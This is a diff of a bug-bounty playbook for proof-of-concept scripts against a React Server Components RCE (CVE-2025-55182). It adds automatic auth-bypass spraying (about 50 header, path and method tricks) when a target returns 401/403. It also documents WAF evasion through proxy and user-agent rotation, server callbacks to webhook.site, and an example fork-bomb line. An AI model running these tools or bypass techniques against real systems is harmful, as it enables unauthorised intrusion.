@@ -1,6 +1,6 @@
-# React2Shell PoC Testing Playbook v2.17
+# React2Shell PoC Testing Playbook v2.18
 
-**Version:** v2.17 | **Updated:** December 6, 2025
+**Version:** v2.18 | **Updated:** December 6, 2025
 
 This playbook provides safe, one-liner proof-of-concept commands for demonstrating CVE-2025-55182 (React Server Components RCE) to bug bounty programs.
 
@@ -17,7 +17,7 @@ export PROXY="http://username:password@p.webshare.io:80"
 # Step 1: Validate vulnerability exists (SAFE - no exploitation)
 python3 safe_poc_validator.py -u https://target.com -o validation_evidence.json
 
-# Step 2: Prove code execution with math calculation (SAFE - harmless operation)
+# Step 2: Prove code execution with math calculation + auto auth bypass
 python3 math_poc.py -u https://target.com -o math_evidence.json
 
 # Step 3 (Optional): With callback verification (MOST CONVINCING)
@@ -28,6 +28,7 @@ That's it! The scripts automatically:
 - Use your `$PROXY` for IP rotation
 - Rotate user-agents to avoid WAF detection
 - Add bug bounty headers (`X-Bug-Bounty-Handle: apskis`)
+- **NEW: Auto-run auth bypass tests on 401/403 responses**
 - Collect timestamps and metadata for evidence
 - Save detailed JSON evidence files
 
@@ -127,10 +128,11 @@ python3 safe_poc_validator.py -u https://target.com --timeout 30 -o validation_e
 
 ### Level 2: Code Execution Proof (`math_poc.py`)
 
-**Purpose:** Demonstrate actual code execution using a harmless mathematical calculation.
+**Purpose:** Demonstrate actual code execution using a harmless mathematical calculation. **Automatically tests auth bypasses on 401/403.**
 
 ```bash
 # Basic usage (uses $PROXY automatically)
+# If 401/403 received, automatically runs ~50 auth bypass tests
 python3 math_poc.py -u https://target.com
 
 # Save evidence
@@ -139,8 +141,8 @@ python3 math_poc.py -u https://target.com -o math_evidence.json
 # With callback verification (MOST CONVINCING)
 python3 math_poc.py -u https://target.com --callback https://webhook.site/YOUR-ID -o math_evidence.json
 
-# With explicit proxy
-python3 math_poc.py -u https://target.com --proxy "$PROXY" -o math_evidence.json
+# Disable auth bypass testing (faster, less traffic)
+python3 math_poc.py -u https://target.com --no-auth-bypass
 ```
 
 **What it does:**
@@ -148,6 +150,7 @@ python3 math_poc.py -u https://target.com --proxy "$PROXY" -o math_evidence.json
 - Sends payload that attempts to execute calculation on server
 - Checks response for calculation result (proves code execution)
 - Optionally sends result to callback URL (double verification)
+- **On 401/403: Automatically tests ~50 auth bypass techniques**
 - Saves full metadata for evidence
 
 **Why this is safe:**
@@ -155,6 +158,72 @@ python3 math_poc.py -u https://target.com --proxy "$PROXY" -o math_evidence.json
 - No data exfiltration
 - No file system access
 - Easily explainable to bug bounty programs
+
+---
+
+## v2.18: Automatic Auth Bypass Testing
+
+When `math_poc.py` receives a **401 Unauthorized** or **403 Forbidden** response, it automatically tests ~50 bypass techniques to find potential auth bypass → RCE chains.
+
+### What Gets Tested
+
+| Category | Techniques |
+|----------|------------|
+| **Path Manipulation** | Trailing slash, null byte, double slash, encoding, case variation, semicolon |
+| **Method Variation** | GET, PUT, PATCH, OPTIONS instead of POST |
+| **Header Injection** | X-Forwarded-For, X-Original-URL, X-Rewrite-URL, Host override, X-Real-IP |
+| **Content-Type** | application/json, text/plain, form-urlencoded, none |
+| **Next.js Specific** | RSC header, Next-Action variations, Next-Router-State-Tree |
+| **Alt Endpoints** | /api/__nextjs_action, /_rsc, /api/invoke, etc. |
+
+### Behavior
+
+| Initial Response | Auth Bypass Tests |
+|------------------|-------------------|
+| **200 OK** | ❌ Skips (already working) |
+| **401 Unauthorized** | ✅ Auto-runs ~50 tests |
+| **403 Forbidden** | ✅ Auto-runs ~50 tests |
+| **404 Not Found** | ❌ Skips (endpoint doesn't exist) |
+
+### Output Example
+
+```
+[AUTO] 401 detected - running auth bypass tests...
+    (disable with --no-auth-bypass)
+
+============================================================
+[AUTH BYPASS TESTING]
+============================================================
+[*] Testing 50 bypass techniques...
+[*] Looking for non-401/403 responses...
+
+[✓] Path: Trailing slash: HTTP 200 - POTENTIAL BYPASS!
+[?] Header: X-Forwarded-For=127.0.0.1: HTTP 302 - Interesting response
+
+============================================================
+BYPASS TEST RESULTS
+============================================================
+
+[SUCCESS] Found 1 potential bypass(es)!
+[!] These returned HTTP 200 - may allow unauthenticated access
+
+  • Path: Trailing slash
+    URL: https://target.com/_next/rsc/
+    Method: POST
+    Response: ...
+
+[CRITICAL] If callback received, this is AUTH BYPASS + RCE chain!
+```
+
+### Bug Chain Reporting
+
+If auth bypass techniques succeed, you may have discovered a **critical bug chain**:
+
+```
+AUTH BYPASS (401→200) + RCE (CVE-2025-55182) = CRITICAL SEVERITY
+```
+
+Report this as a chained vulnerability for maximum impact.
 
 ---
 
@@ -191,14 +260,15 @@ python3 math_poc.py \
 **What to look for:**
 1. **In response:** Calculation result (e.g., "8" from "5 + 3")
 2. **In webhook.site:** Incoming request from the server
+3. **On 401/403:** Check bypass test results for potential chains
 
-If both appear, you have definitive proof of code execution.
+If callback received with a bypass technique, you have **AUTH BYPASS + RCE chain**.
 
 ### Step 4: Collect Evidence
 
 Your evidence files are ready:
 - `validation_evidence.json` - Endpoint validation results
-- `math_evidence.json` - Code execution proof with metadata
+- `math_evidence.json` - Code execution proof with metadata + auth bypass results
 - Screenshot of webhook.site showing callback (if used)
 
 ---
@@ -221,9 +291,7 @@ All POC scripts automatically capture and include in evidence:
 
 ---
 
-## v2.17 Features (Matching Scanner Style)
-
-Both POC scripts now include all the features from the v2.17 scanner:
+## v2.18 Features
 
 | Feature | Description |
 |---------|-------------|
@@ -234,12 +302,13 @@ Both POC scripts now include all the features from the v2.17 scanner:
 | **Timeout Control** | `--timeout` flag for slow connections |
 | **CA Cert Support** | `--ca-cert` for internal/corporate sites |
 | **Credential Masking** | Safe logging with `****:****` |
+| **Auth Bypass Testing** | Auto-runs ~50 techniques on 401/403 |
 
 ---
 
 ## Command Reference
 
-### safe_poc_validator.py
+### safe_poc_validator.py (v2.17)
 
 ```
 usage: safe_poc_validator.py [-h] -u URL [--callback CALLBACK] [--proxy PROXY]
@@ -254,11 +323,11 @@ Options:
   --ca-cert CA_CERT      CA certificate bundle for internal sites
 ```
 
-### math_poc.py
+### math_poc.py (v2.18)
 
 ```
 usage: math_poc.py [-h] -u URL [-e ENDPOINT] [--proxy PROXY] [--callback CALLBACK]
-                   [-o OUTPUT] [--timeout TIMEOUT] [--ca-cert CA_CERT]
+                   [-o OUTPUT] [--timeout TIMEOUT] [--ca-cert CA_CERT] [--no-auth-bypass]
 
 Options:
   -u, --url URL          Target URL (required)
@@ -268,6 +337,7 @@ Options:
   -o, --output OUTPUT    Save results to JSON
   --timeout TIMEOUT      Request timeout seconds (default: 15)
   --ca-cert CA_CERT      CA certificate bundle for internal sites
+  --no-auth-bypass       Disable automatic auth bypass testing on 401/403
 ```
 
 ---
@@ -278,10 +348,11 @@ Before submitting your bug bounty report:
 
 ```
 □ validation_evidence.json - Endpoint validation results
-□ math_evidence.json - Code execution proof (if applicable)
+□ math_evidence.json - Code execution proof + auth bypass results
 □ Screenshot of webhook.site callback (if used)
 □ Screenshot of vulnerable endpoint response
 □ Screenshot of React version in JS bundle (from scanner results)
+□ Screenshot of successful auth bypass (if found)
 □ Video recording of POC execution (optional but impressive)
 ```
 
@@ -318,6 +389,13 @@ If still blocked, try:
 2. Waiting 5-10 minutes before retrying
 3. Checking if target has IP-based rate limiting
 
+### 401/403 Responses
+
+If you get 401/403, the script automatically tests auth bypasses. If all bypasses fail:
+- The endpoint has proper authentication
+- Try alternative endpoints from scanner results
+- Report as "potentially vulnerable, requires authentication"
+
 ---
 
 ## What NOT to Do
@@ -349,7 +427,7 @@ while True: fork()  # NEVER
 # GOOD - Safe validation
 python3 safe_poc_validator.py -u https://target.com -o evidence.json
 
-# GOOD - Math-based proof
+# GOOD - Math-based proof with auto auth bypass
 python3 math_poc.py -u https://target.com --callback https://webhook.site/ID -o proof.json
 ```
 
@@ -371,6 +449,11 @@ When submitting to bug bounty programs, include:
 Remote Code Execution (RCE) via CVE-2025-55182 in React Server Components
 ```
 
+**If auth bypass found:**
+```
+Auth Bypass + Remote Code Execution Chain via CVE-2025-55182
+```
+
 ### Summary
 ```
 The target application uses React Server Components vulnerable to CVE-2025-55182,
@@ -378,7 +461,7 @@ allowing unauthenticated remote code execution. CVSS: 10.0 (Critical).
 
 Evidence attached:
 - validation_evidence.json
-- math_evidence.json
+- math_evidence.json (includes auth bypass test results)
 - callback_screenshot.png (if applicable)
 ```
 
@@ -391,7 +474,7 @@ Evidence attached:
 # 1. Run validation
 python3 safe_poc_validator.py -u https://target.com -o validation_evidence.json
 
-# 2. Run math POC (optional)
+# 2. Run math POC (auto-tests auth bypasses on 401/403)
 python3 math_poc.py -u https://target.com --callback https://webhook.site/ID -o math_evidence.json
 ```
 
@@ -417,4 +500,4 @@ npm install next@15.0.5
 
 ---
 
-**Remember:** The goal is to prove the vulnerability exists safely. Math calculations and callback verification are sufficient evidence for any bug bounty program. Never cause actual harm.
+**Remember:** The goal is to prove the vulnerability exists safely. Math calculations, callback verification, and auth bypass testing are sufficient evidence for any bug bounty program. Never cause actual harm.
